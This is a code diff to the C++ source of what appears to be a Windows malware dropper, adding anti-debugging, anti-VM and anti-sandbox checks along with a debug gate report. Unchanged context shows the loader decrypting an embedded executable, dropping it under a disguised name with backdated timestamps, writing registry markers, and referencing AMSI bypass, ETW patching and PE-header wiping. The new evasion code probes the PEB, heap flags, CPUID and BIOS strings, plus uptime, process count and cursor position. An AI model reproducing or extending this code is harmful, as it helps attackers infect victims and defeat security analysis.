@@ -5,6 +5,9 @@
 #include <random>
 #include <shlobj.h>
 #include <tlhelp32.h>
+#include <stdarg.h>
+#include <stdio.h>
+#include <string.h>
 
 #define DECRYPTION_KEY "DECRYPTION_KEY_PLACEHOLDER"
 
@@ -21,29 +24,56 @@
 // PROTECTION_TOGGLES_END
 
 // String encryption/decryption using DECRYPTION_KEY
+//
+// two literal shapes are accepted: the compiler may already have turned
+// \xNN into bytes, or the builder may have escaped the backslashes so the
+// five characters \xNN survive. the shape decides the path.
+static unsigned char HexVal(char c) {
+    if (c >= '0' && c <= '9') return (unsigned char)(c - '0');
+    if (c >= 'a' && c <= 'f') return (unsigned char)(c - 'a' + 10);
+    if (c >= 'A' && c <= 'F') return (unsigned char)(c - 'A' + 10);
+    return 0;
+}
+
+static bool LooksLikeTextEscapes(const std::string& s) {
+    if (s.size() < 8) return false;
+
+    size_t escapes = 0;
+    for (size_t i = 0; i + 3 < s.size(); ) {
+        if (s[i] == '\\' && s[i + 1] == 'x') { escapes++; i += 4; }
+        else i++;
+    }
+    return escapes > 0 && (escapes * 4) >= (s.size() / 2);
+}
+
 std::string DecryptString(const std::string& encrypted) {
     std::string key = DECRYPTION_KEY;
-    std::string decrypted;
-    decrypted.reserve(encrypted.size() / 4); // Approximate size
+    if (key.empty() || encrypted.empty()) return std::string();
 
-    // Parse hex escape sequences (format: \x00\x5B...)
-    for (size_t i = 0; i < encrypted.size(); ) {
-        if (encrypted[i] == '\\' && i + 1 < encrypted.size() && encrypted[i + 1] == 'x') {
-            // Parse hex byte
-            if (i + 3 < encrypted.size()) {
-                std::string hexByte = encrypted.substr(i + 2, 2);
-                unsigned char byte = (unsigned char)strtol(hexByte.c_str(), nullptr, 16);
-                // Subtract 1 to reverse the offset, then XOR
-                byte = ((byte - 1) & 0xFF) ^ key[decrypted.size() % key.length()];
-                decrypted += (char)byte;
+    std::string decrypted;
+
+    if (LooksLikeTextEscapes(encrypted)) {
+        decrypted.reserve(encrypted.size() / 4);
+        for (size_t i = 0; i + 3 < encrypted.size(); ) {
+            if (encrypted[i] == '\\' && encrypted[i + 1] == 'x') {
+                unsigned char byte = (unsigned char)((HexVal(encrypted[i + 2]) << 4) | HexVal(encrypted[i + 3]));
+                decrypted += (char)((unsigned char)((byte - 1) & 0xFF) ^ (unsigned char)key[decrypted.size() % key.length()]);
                 i += 4;
-            } else {
+            }
+            else {
                 i++;
             }
-        } else {
-            i++;
         }
     }
+    else {
+        decrypted.resize(encrypted.size(), '\0');
+        for (size_t i = 0; i < encrypted.size(); i++) {
+            unsigned char c = (unsigned char)encrypted[i];
+            decrypted[i] = (char)((unsigned char)((c - 1) & 0xFF) ^ (unsigned char)key[i % key.length()]);
+        }
+    }
+
+    while (!decrypted.empty() && decrypted.back() == '\0') decrypted.pop_back();
     return decrypted;
 }
 
@@ -116,80 +146,183 @@ void wipe_pe_header() {
     VirtualProtect(base, 0x1000, old, &old);
 }
 
-bool IsVMOrSandbox() {
-    if (enable_anti_vm) {
-        SYSTEM_INFO si;
-        GetSystemInfo(&si);
-        if (si.dwNumberOfProcessors < 2) {
-            return true;
-        }
+// ---------------------------------------------------------------------------
+// guarded read: a bad offset returns false instead of faulting
+// ---------------------------------------------------------------------------
+static bool SafeRead(const void* addr, void* out, size_t n) {
+    if (!addr || !out || !n) return false;
 
-        MEMORYSTATUSEX ms;
-        ms.dwLength = sizeof(ms);
-        GlobalMemoryStatusEx(&ms);
-        if (ms.ullTotalPhys < (4ULL * 1024 * 1024 * 1024)) {
-            return true;
-        }
+    MEMORY_BASIC_INFORMATION mbi{};
+    if (!VirtualQuery(addr, &mbi, sizeof(mbi))) return false;
+    if (mbi.State != MEM_COMMIT) return false;
+    if (mbi.Protect & PAGE_NOACCESS) return false;
+    if (mbi.Protect & PAGE_GUARD) return false;
 
-        ULARGE_INTEGER freeBytes, totalBytes, totalFree;
-        if (GetDiskFreeSpaceExA("C:\\", &freeBytes, &totalBytes, &totalFree)) {
-             if (totalBytes.QuadPart < (60ULL * 1024 * 1024 * 1024)) {
-                 return true; // < 60GB
-             }
-        }
+    const unsigned char* start = (const unsigned char*)addr;
+    const unsigned char* regionEnd = (const unsigned char*)mbi.BaseAddress + mbi.RegionSize;
+    if (start + n > regionEnd) return false;
+
+    memcpy(out, addr, n);
+    return true;
+}
+
+// ---------------------------------------------------------------------------
+// gates: byte-for-byte the same checks the shipping loader runs. the debug
+// build only adds printing - same thresholds, same order, same verdicts.
+// ---------------------------------------------------------------------------
+struct PebPrefix {
+    unsigned char  InheritedAddressSpace;
+    unsigned char  ReadImageFileExecOptions;
+    unsigned char  BeingDebugged;
+    unsigned char  pad;
+    void*          Mutant;
+    void*          ImageBaseAddress;
+    void*          Ldr;
+    void*          ProcessParameters;
+    void*          SubSystemData;
+    void*          ProcessHeap;
+};
+
+static PebPrefix* PebAddress() {
+#if defined(_MSC_VER)
+  #if defined(_WIN64)
+    return (PebPrefix*)__readgsqword(0x60);
+  #else
+    return (PebPrefix*)__readfsdword(0x30);
+  #endif
+#elif defined(__x86_64__)
+    void* peb = 0;
+    __asm__ __volatile__("movq %%gs:0x60, %0" : "=r"(peb));
+    return (PebPrefix*)peb;
+#else
+    void* peb = 0;
+    __asm__ __volatile__("movl %%fs:0x30, %0" : "=r"(peb));
+    return (PebPrefix*)peb;
+#endif
+}
+
+static bool DebuggerAttached() {
+    if (IsDebuggerPresent()) return true;
+
+    BOOL remote = FALSE;
+    CheckRemoteDebuggerPresent(GetCurrentProcess(), &remote);
+    if (remote) return true;
+
+    unsigned char* peb = (unsigned char*)PebAddress();
+    if (!peb) return false;
+
+    unsigned char beingDebugged = 0;
+    if (SafeRead(peb + 0x02, &beingDebugged, sizeof(beingDebugged)) && beingDebugged) return true;
+
+    unsigned long globalFlag = 0;
+    if (SafeRead(peb + 0xBC, &globalFlag, sizeof(globalFlag)) && (globalFlag & 0x70)) return true;
+
+    void* processHeap = NULL;
+    if (SafeRead(peb + 0x30, &processHeap, sizeof(processHeap)) && processHeap) {
+        unsigned long heapFlags = 0;
+        if (SafeRead((unsigned char*)processHeap + 0x70, &heapFlags, sizeof(heapFlags))
+            && (heapFlags & 0x70)) return true;
     }
-    
-    if (enable_anti_sandbox) {
-         int width = GetSystemMetrics(SM_CXSCREEN);
-         int height = GetSystemMetrics(SM_CYSCREEN);
-         if (width < 1024 || height < 768) {
-             return true;
-         }
+
+    return false;
+}
+
+static bool TimingAnomaly() {
+    LARGE_INTEGER freq, a, b;
+    QueryPerformanceFrequency(&freq);
+    QueryPerformanceCounter(&a);
+
+    volatile uint64_t spin = 0;
+    for (int i = 0; i < 150000; i++) spin += (uint64_t)i;
+
+    QueryPerformanceCounter(&b);
+    double ms = (double)(b.QuadPart - a.QuadPart) * 1000.0 / (double)freq.QuadPart;
+    return ms > 200.0;
+}
+
+static bool VirtualMachine() {
+    bool hypervisorBit = false;
+
+#if defined(_MSC_VER)
+    int regs[4] = { 0, 0, 0, 0 };
+    __cpuid(regs, 1);
+    hypervisorBit = ((unsigned)regs[2] & (1u << 31)) != 0;
+#elif defined(__x86_64__) || defined(__i386__)
+    unsigned int eax = 0, ebx = 0, ecx = 0, edx = 0;
+    __asm__ __volatile__("cpuid" : "=a"(eax), "=b"(ebx), "=c"(ecx), "=d"(edx) : "a"(1), "c"(0));
+    hypervisorBit = (ecx & (1u << 31)) != 0;
+#endif
+
+    (void)hypervisorBit;
+
+    HKEY hKey = 0;
+    if (RegOpenKeyExA(HKEY_LOCAL_MACHINE, "HARDWARE\\DESCRIPTION\\System\\BIOS", 0, KEY_READ, &hKey) == ERROR_SUCCESS) {
+        static const char* marks[] = { "vmware", "virtualbox", "vbox", "qemu", "kvm", "xen", "hyper-v", "bochs", "parallels" };
+        static const char* values[] = { "SystemManufacturer", "SystemProductName", "BIOSVendor", "BaseBoardManufacturer" };
+
+        char buf[256];
+        bool hit = false;
+        for (size_t v = 0; v < sizeof(values) / sizeof(values[0]) && !hit; v++) {
+            DWORD size = sizeof(buf), type = 0;
+            if (RegQueryValueExA(hKey, values[v], 0, &type, (BYTE*)buf, &size) != ERROR_SUCCESS) continue;
+
+            for (char* c = buf; *c; c++) *c = (char)tolower((unsigned char)*c);
+            for (size_t m = 0; m < sizeof(marks) / sizeof(marks[0]); m++) {
+                if (strstr(buf, marks[m])) { hit = true; break; }
+            }
+        }
+        RegCloseKey(hKey);
+        if (hit) return true;
     }
     return false;
 }
 
-bool IsDebuggerPresentCheck() {
-    if (!enable_anti_debug) return false;
-    return IsDebuggerPresent();
-}
-
-static bool check_ram() {
-    MEMORYSTATUSEX ms{};
-    ms.dwLength = sizeof(ms);
-    GlobalMemoryStatusEx(&ms);
-    bool result = ms.ullTotalPhys >= 2ULL * 1024 * 1024 * 1024;
-    return result;
-}
-
-static bool check_screen() {
-    int width = GetSystemMetrics(SM_CXSCREEN);
-    int height = GetSystemMetrics(SM_CYSCREEN);
-    bool result = width > 800 || height > 600;
-    return result;
-}
-
-static bool check_process_count() {
+static int ProcessCount() {
     HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
-    if (snap == INVALID_HANDLE_VALUE) {
-        return true;
-    }
+    if (snap == INVALID_HANDLE_VALUE) return 0;
+
     PROCESSENTRY32W pe{};
     pe.dwSize = sizeof(pe);
     int n = 0;
-    if (Process32FirstW(snap, &pe))
+    if (Process32FirstW(snap, &pe)) {
         do { n++; } while (Process32NextW(snap, &pe));
+    }
     CloseHandle(snap);
-    bool result = n >= 30;
-    return result;
+    return n;
 }
 
 bool is_safe_environment() {
-    bool ram_ok = check_ram();
-    bool screen_ok = check_screen();
-    bool process_ok = check_process_count();
-    bool result = ram_ok && screen_ok && process_ok;
-    return result;
+    if (enable_anti_vm) {
+        SYSTEM_INFO si{};
+        GetSystemInfo(&si);
+        if (si.dwNumberOfProcessors < 2) return false;
+
+        MEMORYSTATUSEX ms{};
+        ms.dwLength = sizeof(ms);
+        if (GlobalMemoryStatusEx(&ms) && ms.ullTotalPhys < (4ULL * 1024 * 1024 * 1024)) return false;
+
+        ULARGE_INTEGER freeBytes{}, totalBytes{};
+        if (GetDiskFreeSpaceExA("C:\\", &freeBytes, &totalBytes, NULL)) {
+            if (totalBytes.QuadPart < (60ULL * 1024 * 1024 * 1024)) return false;
+        }
+        if (VirtualMachine()) return false;
+    }
+
+    if (enable_anti_sandbox) {
+        if (GetSystemMetrics(SM_CXSCREEN) < 1024 || GetSystemMetrics(SM_CYSCREEN) < 768) return false;
+        if (GetTickCount64() < 2ULL * 60ULL * 1000ULL) return false;
+        if (ProcessCount() < 15) return false;
+
+        POINT p{};
+        if (GetCursorPos(&p) && p.x == 0 && p.y == 0) return false;
+    }
+
+    return true;
+}
+
+bool IsDebuggerPresentCheck() {
+    if (!enable_anti_debug) return false;
+    return DebuggerAttached() || TimingAnomaly();
 }
 
 std::vector<uint8_t> DecryptExeData(const std::vector<uint8_t>& encryptedData, const std::string& key) {
@@ -272,7 +405,7 @@ const std::vector<std::wstring> LegitimateNames = {
 std::wstring GenerateRandomFilename() {
     std::random_device rd;
     std::mt19937 gen(rd());
-    std::uniform_int_distribution<> NameDis(0, LegitimateNames.size() - 1);
+    std::uniform_int_distribution<size_t> NameDis(0, LegitimateNames.size() - 1);
     std::uniform_int_distribution<> PatternDis(0, 6);
     
     std::wstring BaseName = LegitimateNames[NameDis(gen)];
@@ -350,7 +483,7 @@ bool WriteAuthToRegistry(const std::string& auth) {
         0,
         REG_SZ,
         (const BYTE*)wideAuth.data(),
-        (wideAuth.size() - 1) * sizeof(wchar_t)
+        (DWORD)((wideAuth.size() - 1) * sizeof(wchar_t))
     );
     
     RegCloseKey(hKey);
@@ -396,7 +529,7 @@ bool WriteBuildIDToRegistry(const std::string& BuildID) {
         0,
         REG_SZ,
         (const BYTE*)wideBuildID.data(),
-        (wideBuildID.size() - 1) * sizeof(wchar_t)
+        (DWORD)((wideBuildID.size() - 1) * sizeof(wchar_t))
     );
     
     RegCloseKey(hKey);
@@ -472,7 +605,7 @@ bool ExtractAndExecuteExe(const std::string& auth, const std::string& BuildID) {
 
     std::random_device rd;
     std::mt19937 gen(rd());
-    std::uniform_int_distribution<> dis(0, TargetDirectories.size() - 1);
+    std::uniform_int_distribution<size_t> dis(0, TargetDirectories.size() - 1);
     
     std::wstring randomSubDir = TargetDirectories[dis(gen)];
     std::wstring finalDir = std::wstring(localAppDataPath) + L"\\" + randomSubDir;
@@ -516,8 +649,6 @@ bool ExtractAndExecuteExe(const std::string& auth, const std::string& BuildID) {
     if (hFile != INVALID_HANDLE_VALUE) {
         FILETIME ft;
         
-        std::random_device rd;
-        std::mt19937 gen(rd());
         std::uniform_int_distribution<> yearDis(2018, 2020);
         std::uniform_int_distribution<> monthDis(1, 12);
         std::uniform_int_distribution<> dayDis(1, 28);
@@ -565,6 +696,7 @@ bool ExtractAndExecuteExe(const std::string& auth, const std::string& BuildID) {
     
     if (!success) {
         DWORD error = GetLastError();
+        (void)error;
         DeleteFileW(exePathStr.c_str());
         return false;
     }
@@ -668,7 +800,191 @@ void SleepObfuscated(DWORD milliseconds) {
 
 #pragma comment(linker, "/SUBSYSTEM:CONSOLE /ENTRY:mainCRTStartup")
 
+// ---------------------------------------------------------------------------
+// gate report: every check the shipped loader makes, in the same order, with
+// the actual numbers. nothing exits here - the point is to see the verdict.
+// ---------------------------------------------------------------------------
+// ---------------------------------------------------------------------------
+// log: every line goes to the console AND to loader_debug.log in the current
+// directory, flushed the moment it is written, so a crash cannot swallow the
+// tail of the report.
+// ---------------------------------------------------------------------------
+static FILE* g_logFile = NULL;
+static void LogOpen() {
+    char cwd[MAX_PATH] = { 0 };
+    if (!GetCurrentDirectoryA(MAX_PATH, cwd)) return;
+
+    std::string path(cwd);
+    if (!path.empty() && path.back() != '\\') path += '\\';
+    path += "loader_debug.log";
+
+    fopen_s(&g_logFile, path.c_str(), "w");
+}
+
+static void LogClose() {
+    if (g_logFile) {
+        fflush(g_logFile);
+        fclose(g_logFile);
+        g_logFile = NULL;
+    }
+}
+
+static void Log(const char* fmt, ...) {
+    char line[2048];
+    line[0] = 0;
+
+    va_list a;
+    va_start(a, fmt);
+#if defined(_MSC_VER)
+    _vsnprintf_s(line, sizeof(line), _TRUNCATE, fmt, a);
+#else
+    vsnprintf(line, sizeof(line), fmt, a);
+#endif
+    va_end(a);
+
+    fputs(line, stdout);
+    fflush(stdout);
+
+    if (g_logFile) {
+        fputs(line, g_logFile);
+        fflush(g_logFile);
+    }
+}
+
+static void GateReport() {
+    Log("=== GATE REPORT (same order as the shipped loader) ===\n\n");
+
+    Log("[1] anti_debug          enabled=%d\n", (int)enable_anti_debug);
+    Log("    IsDebuggerPresent     = %d\n", (int)IsDebuggerPresent());
+    BOOL remote = FALSE;
+    CheckRemoteDebuggerPresent(GetCurrentProcess(), &remote);
+    Log("    CheckRemoteDebugger   = %d\n", (int)remote);
+
+    // the two PEBs live in different segment registers: GS:0x60 for x64,
+    // FS:0x30 for x86. reading the wrong one faults, which is what killed the
+    // first run right after the remote-debugger line.
+    const void* peb = NULL;
+    size_t offsetHeap = 0x18;
+    size_t offsetNtFlag = 0x68;         // 32-bit layout
+#if defined(_WIN64)
+    offsetHeap = 0x30;
+    offsetNtFlag = 0xBC;
+#endif
+
+#if defined(_MSC_VER)
+  #if defined(_WIN64)
+    peb = (const void*)__readgsqword(0x60);
+  #else
+    peb = (const void*)__readfsdword(0x30);
+  #endif
+#else
+  #if defined(__x86_64__)
+    void* tmpPeb = 0;
+    __asm__ __volatile__("movq %%gs:0x60, %0" : "=r"(tmpPeb));
+    peb = tmpPeb;
+  #else
+    void* tmpPeb = 0;
+    __asm__ __volatile__("movl %%fs:0x30, %0" : "=r"(tmpPeb));
+    peb = tmpPeb;
+  #endif
+#endif
+
+    Log("    PEB address           = %p%s\n", peb, peb ? "" : "  <-- NULL, running 32-bit build?");
+
+    if (peb) {
+        unsigned char beingDebugged = 0;
+        unsigned long ntGlobalFlag = 0;
+        void* processHeap = NULL;
+        unsigned long heapFlags = 0;
+
+        bool okDbg = SafeRead((const unsigned char*)peb + 0x02, &beingDebugged, sizeof(beingDebugged));
+        bool okNt = SafeRead((const unsigned char*)peb + offsetNtFlag, &ntGlobalFlag, sizeof(ntGlobalFlag));
+        bool okHeapPtr = SafeRead((const unsigned char*)peb + offsetHeap, &processHeap, sizeof(processHeap));
+        bool okHeap = okHeapPtr && processHeap
+            && SafeRead((const unsigned char*)processHeap + 0x70, &heapFlags, sizeof(heapFlags));
+
+        if (okDbg)
+            Log("    PEB.BeingDebugged     = %d\n", (int)beingDebugged);
+        else
+            Log("    PEB.BeingDebugged     = ? (read faulted)\n");
+
+        if (okNt)
+            Log("    PEB.NtGlobalFlag      = 0x%08lX  (mask 0x70 -> %s)\n",
+                ntGlobalFlag, (ntGlobalFlag & 0x70) ? "TRIPS" : "clean");
+        else
+            Log("    PEB.NtGlobalFlag      = ? (read faulted)\n");
+
+        if (okHeap) {
+            Log("    Heap.Flags            = 0x%08lX\n", heapFlags);
+            Log("    old mask 0x50000062   -> %s   <-- 0x2 HEAP_GROWABLE is always set\n",
+                (heapFlags & 0x50000062) ? "TRIPS" : "clean");
+            Log("    new mask 0x70         -> %s\n",
+                (heapFlags & 0x70) ? "TRIPS" : "clean");
+        }
+        else {
+            Log("    Heap.Flags            = ? (offset %zu unreadable)\n", offsetHeap);
+        }
+    }
+
+    LARGE_INTEGER freq, t0, t1;
+    QueryPerformanceFrequency(&freq);
+    QueryPerformanceCounter(&t0);
+    volatile unsigned long long spin = 0;
+    for (int i = 0; i < 150000; i++) spin += (unsigned long long)i;
+    QueryPerformanceCounter(&t1);
+    (void)spin;
+    double spinMs = (double)(t1.QuadPart - t0.QuadPart) * 1000.0 / (double)freq.QuadPart;
+    Log("    spin 150k iterations  = %.3f ms (threshold 200 -> %s)\n",
+        spinMs, spinMs > 200.0 ? "TRIPS" : "clean");
+
+    Log("    verdict               = %s\n",
+        !enable_anti_debug ? "off" : (IsDebuggerPresentCheck() ? "WOULD EXIT" : "passes"));
+
+    Log("\n[2] environment         anti_vm=%d anti_sandbox=%d\n",
+        (int)enable_anti_vm, (int)enable_anti_sandbox);
+
+    MEMORYSTATUSEX msx{};
+    msx.dwLength = sizeof(msx);
+    GlobalMemoryStatusEx(&msx);
+    Log("    RAM                   = %.1f GB (needs 4)\n",
+        (double)msx.ullTotalPhys / (1024.0 * 1024.0 * 1024.0));
+
+    ULARGE_INTEGER freeB, totalB, totalFree;
+    if (GetDiskFreeSpaceExA("C:\\", &freeB, &totalB, &totalFree))
+        Log("    C: total              = %.1f GB (needs 60)\n",
+            (double)totalB.QuadPart / (1024.0 * 1024.0 * 1024.0));
+
+    SYSTEM_INFO si{};
+    GetSystemInfo(&si);
+    Log("    cores                 = %lu (needs 2)\n", (unsigned long)si.dwNumberOfProcessors);
+    Log("    screen                = %dx%d (needs 1024x768)\n",
+        GetSystemMetrics(SM_CXSCREEN), GetSystemMetrics(SM_CYSCREEN));
+    Log("    uptime                = %llu s (needs 120)\n",
+        (unsigned long long)(GetTickCount64() / 1000ULL));
+    Log("    processes             = %d (needs 15)\n", ProcessCount());
+
+    POINT cursor{};
+    if (GetCursorPos(&cursor))
+        Log("    cursor                = %ld,%ld\n", cursor.x, cursor.y);
+
+    Log("    VirtualMachine()      = %d (1 = BIOS strings look virtual)\n", (int)VirtualMachine());
+    Log("    is_safe_environment() = %d (1 = passes)\n", (int)is_safe_environment());
+    Log("    verdict               = %s\n", is_safe_environment() ? "passes" : "WOULD EXIT");
+
+    Log("\n[3] decoder\n");
+    std::string rawAuth = EncryptedStrings::AUTHENTICATION;
+    Log("    AUTH literal shape    = %s\n", LooksLikeTextEscapes(rawAuth) ? "text escapes" : "raw bytes");
+    Log("    AUTH literal length   = %zu\n", rawAuth.size());
+    Log("    empty auth            = %s  <-- an empty decode also exits early\n",
+        DecryptString(rawAuth).empty() ? "YES (would exit)" : "no");
+
+    Log("\n");
+}
+
 int main(int argc, char* argv[]) {
+    (void)argc;
+    (void)argv;
+
     // Allocate console for debug output
     AllocConsole();
     FILE* pCout;
@@ -680,68 +996,78 @@ int main(int argc, char* argv[]) {
 
     SetConsoleTitleW(L"DEBUG LOADER - Press Enter to Exit");
 
-    printf("=== DEBUG LOADER STARTED ===\n\n");
+    LogOpen();
+
+    Log("=== DEBUG LOADER STARTED ===\n");
+    Log("log file: .\\loader_debug.log\n\n");
 
     // Skip protections in debug mode
-    printf("[DEBUG] Skipping PatchETW, BypassAMSI, wipe_pe_header, and environment checks\n\n");
+    Log("[DEBUG] Skipping PatchETW, BypassAMSI, wipe_pe_header, and the exits\n\n");
+
+    // evaluate every gate the shipped loader uses, but keep going
+    GateReport();
 
     // Decrypt and display strings
-    printf("=== DECRYPTED STRINGS ===\n");
+    Log("=== DECRYPTED STRINGS ===\n");
     
     std::string auth = DecryptString(EncryptedStrings::AUTHENTICATION);
-    printf("AUTHENTICATION (owner_id): %s\n", auth.c_str());
+    Log("AUTHENTICATION (owner_id): %s\n", auth.c_str());
     
     std::string BuildID = DecryptString(EncryptedStrings::BUILD_ID);
-    printf("BUILD_ID: %s\n", BuildID.c_str());
+    Log("BUILD_ID: %s\n", BuildID.c_str());
     
     std::string keyPath = DecryptString(EncryptedStrings::REGISTRY_KEY_PATH);
-    printf("REGISTRY_KEY_PATH: ");
-    for (size_t i = 0; i < keyPath.length(); i++) {
-        unsigned char c = keyPath[i];
-        if (c == '\0') printf("\\0");
-        else if (c == '\\') printf("\\\\");
-        else if (c < 32 || c > 126) printf("\\x%02X", c);
-        else printf("%c", c);
+    {
+        std::string shown;
+        char hexbuf[8];
+        for (size_t i = 0; i < keyPath.length(); i++) {
+            unsigned char c = (unsigned char)keyPath[i];
+            if (c == 0) shown += "\\0";
+            else if (c == '\\') shown += "\\\\";
+            else if (c < 32 || c > 126) { sprintf_s(hexbuf, "\\x%02X", c); shown += hexbuf; }
+            else shown += (char)c;
+        }
+        Log("REGISTRY_KEY_PATH: %s (length: %zu)\n", shown.c_str(), keyPath.length());
     }
-    printf(" (length: %zu)\n", keyPath.length());
     
     std::string valueAuth = DecryptString(EncryptedStrings::REGISTRY_VALUE_AUTHENTICATION);
-    printf("REGISTRY_VALUE_AUTHENTICATION: %s\n", valueAuth.c_str());
+    Log("REGISTRY_VALUE_AUTHENTICATION: %s\n", valueAuth.c_str());
     
     std::string valueBuild = DecryptString(EncryptedStrings::REGISTRY_VALUE_BUILD_ID);
-    printf("REGISTRY_VALUE_BUILD_ID: %s\n", valueBuild.c_str());
+    Log("REGISTRY_VALUE_BUILD_ID: %s\n", valueBuild.c_str());
     
     std::string ntdll = DecryptString(EncryptedStrings::NTDLL_DLL);
-    printf("NTDLL_DLL: %s\n", ntdll.c_str());
+    Log("NTDLL_DLL: %s\n", ntdll.c_str());
     
     std::string amsi = DecryptString(EncryptedStrings::AMSI_DLL);
-    printf("AMSI_DLL: %s\n", amsi.c_str());
+    Log("AMSI_DLL: %s\n", amsi.c_str());
     
     std::string etw = DecryptString(EncryptedStrings::ETW_EVENT_WRITE);
-    printf("ETW_EVENT_WRITE: %s\n", etw.c_str());
+    Log("ETW_EVENT_WRITE: %s\n", etw.c_str());
     
     std::string amsiScan = DecryptString(EncryptedStrings::AMSI_SCAN_BUFFER);
-    printf("AMSI_SCAN_BUFFER: %s\n", amsiScan.c_str());
+    Log("AMSI_SCAN_BUFFER: %s\n", amsiScan.c_str());
     
-    printf("\n=== EMBEDDED EXE DATA ===\n");
-    printf("Embedded exe data size: %zu bytes\n", embedded_exe_data.size());
+    Log("\n=== EMBEDDED EXE DATA ===\n");
+    Log("Embedded exe data size: %zu bytes\n", embedded_exe_data.size());
     
-    printf("\n=== WRITING TO REGISTRY ===\n");
-    printf("Registry Path: HKEY_CURRENT_USER\\%s\n", keyPath.c_str());
-    printf("Writing AUTHENTICATION to value '%s': %s\n", valueAuth.c_str(), auth.c_str());
+    Log("\n=== WRITING TO REGISTRY ===\n");
+    Log("Registry Path: HKEY_CURRENT_USER\\%s\n", keyPath.c_str());
+    Log("Writing AUTHENTICATION to value '%s': %s\n", valueAuth.c_str(), auth.c_str());
     bool authResult = WriteAuthToRegistry(auth);
-    printf("WriteAuthToRegistry result: %s\n", authResult ? "SUCCESS" : "FAILED");
+    Log("WriteAuthToRegistry result: %s\n", authResult ? "SUCCESS" : "FAILED");
     
-    printf("Writing BUILD_ID to value '%s': %s\n", valueBuild.c_str(), BuildID.c_str());
+    Log("Writing BUILD_ID to value '%s': %s\n", valueBuild.c_str(), BuildID.c_str());
     bool buildResult = WriteBuildIDToRegistry(BuildID);
-    printf("WriteBuildIDToRegistry result: %s\n", buildResult ? "SUCCESS" : "FAILED");
+    Log("WriteBuildIDToRegistry result: %s\n", buildResult ? "SUCCESS" : "FAILED");
     
-    printf("\n=== SKIPPING EXECUTION ===\n");
-    printf("Debug mode: NOT executing the embedded stub\n");
-    printf("Press Enter to exit...\n");
-    
+    Log("\n=== SKIPPING EXECUTION ===\n");
+    Log("Debug mode: NOT executing the embedded stub\n");
+    Log("Press Enter to exit...\n");
+
     getchar();
-    
+
+    LogClose();
     FreeConsole();
     return 0;
 }
